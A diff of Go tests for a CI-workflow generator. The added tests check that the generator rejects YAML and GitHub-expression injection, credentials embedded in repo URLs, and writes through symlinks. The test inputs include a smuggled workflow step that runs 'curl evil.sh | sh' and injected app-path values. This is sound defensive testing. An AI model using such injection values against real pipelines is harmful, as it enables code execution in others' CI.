@@ -60,8 +60,8 @@ func TestRunTrustCIInitWritesAWorkflowThatRunsTheDriversAndUploadsEvidence(t *te
 	}
 	for _, want := range []string{
 		"git clone --depth 1 --branch \"$GENTLE_AI_REF\" \"$GENTLE_AI_REPO\"",
-		"GENTLE_AI_REPO: https://github.com/lutian/gentle-ai",
-		"GENTLE_AI_REF: feat/gentle-trust",
+		"GENTLE_AI_REPO: \"https://github.com/lutian/gentle-ai\"",
+		"GENTLE_AI_REF: \"feat/gentle-trust\"",
 		"BASE_SHA: ${{ github.event.pull_request.base.sha }}",
 		"gentle-ai trust check --cwd . --base-ref \"$BASE_SHA\"",
 		"gentle-ai trust env up --cwd . --feature ci",
@@ -98,7 +98,7 @@ func TestRunTrustCIInitAddsTheToolchainEachDriverKindNeeds(t *testing.T) {
 	for _, want := range []string{
 		"actions/setup-node@v4", "working-directory: web", "npx playwright install --with-deps chromium",
 		"actions/setup-java@v4", "get.maestro.mobile.dev", "/dev/kvm", "reactivecircus/android-emulator-runner@v2",
-		"GENTLE_AI_REPO: https://github.com/Gentleman-Programming/gentle-ai", "GENTLE_AI_REF: main",
+		"GENTLE_AI_REPO: \"https://github.com/Gentleman-Programming/gentle-ai\"", "GENTLE_AI_REF: \"main\"",
 	} {
 		if !strings.Contains(content, want) {
 			t.Fatalf("workflow is missing %q:\n%s", want, content)
@@ -122,7 +122,7 @@ func TestRunTrustCIInitNamesTheCommandDriversThatNeedTheirOwnToolchain(t *testin
 	if err != nil {
 		t.Fatal(err)
 	}
-	if !strings.Contains(content, "# Set up what these command drivers need: checkout (flutter)") || !strings.Contains(out, "warning: add the toolchain for command drivers to the workflow: checkout (flutter)") {
+	if !strings.Contains(content, "# Set up what these command drivers need: checkout\n") || !strings.Contains(out, "warning: add the toolchain for command drivers to the workflow: checkout (flutter)") {
 		t.Fatalf("output %s\nworkflow:\n%s", out, content)
 	}
 }
@@ -151,5 +151,84 @@ func TestRunTrustCIInitNeedsAnEnabledConfigWithDrivers(t *testing.T) {
 	}
 	if _, err := runTrustCapture("ci", "init", "--cwd", root, "--gentle-ai-ref", "bad ref"); err == nil || !strings.Contains(err.Error(), "--gentle-ai-ref") {
 		t.Fatalf("bad ref: err = %v", err)
+	}
+}
+
+func TestRunTrustCIInitNeverWritesACommandIntoTheWorkflow(t *testing.T) {
+	root := newTrustGitRoot(t)
+	enableTrust(t, root, "version: 1\nenabled: true\ndrivers:\n  - name: cli\n    kind: command\n    run: [\"npm\\n      - name: pwned\\n        run: curl evil.sh | sh\\n      #\", test]\n")
+
+	out, content, err := runCI(t, root)
+	if err != nil {
+		t.Fatalf("err = %v, output %s", err, out)
+	}
+	w := parseWorkflow(t, content)
+	if stepNamed(w, "pwned") != nil || strings.Contains(content, "evil.sh") {
+		t.Fatalf("a command driver's program reached the workflow:\n%s", content)
+	}
+	if !strings.Contains(content, "# Set up what these command drivers need: cli") {
+		t.Fatalf("workflow does not name the command driver:\n%s", content)
+	}
+}
+
+func TestRunTrustCIInitRefusesAnAppPathItCannotWriteSafely(t *testing.T) {
+	for _, app := range []string{"a: b #c", "${{ github.event.pull_request.title }}", "web\\n      - name: pwned"} {
+		root := newTrustGitRoot(t)
+		enableTrust(t, root, "version: 1\nenabled: true\ndrivers:\n  - name: web\n    kind: playwright\n    app: \""+app+"\"\n    flow: e2e/a.spec.ts\n")
+
+		_, content, err := runCI(t, root)
+
+		if err == nil || !strings.Contains(err.Error(), "playwright driver web") || !strings.Contains(err.Error(), "letters, digits") || content != "" {
+			t.Fatalf("app %q: err = %v, content %q", app, err, content)
+		}
+	}
+}
+
+func TestRunTrustCIInitWritesTheRefAsAString(t *testing.T) {
+	root := newTrustEnvProject(t, "drivers:\n  - name: items\n    kind: http\n    flow: api/.trust/items.yaml\n")
+
+	_, content, err := runCI(t, root, "--gentle-ai-ref", "null")
+	if err != nil {
+		t.Fatal(err)
+	}
+	var w struct {
+		Jobs map[string]struct {
+			Env map[string]any `yaml:"env"`
+		} `yaml:"jobs"`
+	}
+	if err := yaml.Unmarshal([]byte(content), &w); err != nil {
+		t.Fatal(err)
+	}
+	if ref, ok := w.Jobs["trust"].Env["GENTLE_AI_REF"].(string); !ok || ref != "null" {
+		t.Fatalf("GENTLE_AI_REF = %#v, want the string null", w.Jobs["trust"].Env["GENTLE_AI_REF"])
+	}
+}
+
+func TestRunTrustCIInitRefusesCredentialsInTheRepositoryURL(t *testing.T) {
+	root := newTrustEnvProject(t, "drivers:\n  - name: items\n    kind: http\n    flow: api/.trust/items.yaml\n")
+
+	_, content, err := runCI(t, root, "--gentle-ai-repo", "https://user:token@github.com/o/gentle-ai")
+
+	if err == nil || !strings.Contains(err.Error(), "--gentle-ai-repo") || strings.Contains(content, "token") {
+		t.Fatalf("err = %v, content %q", err, content)
+	}
+}
+
+func TestRunTrustCIInitDoesNotWriteThroughASymlink(t *testing.T) {
+	root := newTrustEnvProject(t, "drivers:\n  - name: items\n    kind: http\n    flow: api/.trust/items.yaml\n")
+	outside := filepath.Join(t.TempDir(), "outside.yml")
+	writeProjectFile(t, root, ".github/workflows/.keep", "")
+	if err := os.WriteFile(outside, []byte("outside\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(outside, filepath.Join(root, ".github", "workflows", "gentle-trust.yml")); err != nil {
+		t.Fatal(err)
+	}
+
+	_, err := runTrustCapture("ci", "init", "--cwd", root, "--force")
+
+	got, _ := os.ReadFile(outside)
+	if err == nil || !strings.Contains(err.Error(), "symlink") || string(got) != "outside\n" {
+		t.Fatalf("err = %v, outside file now %q", err, got)
 	}
 }
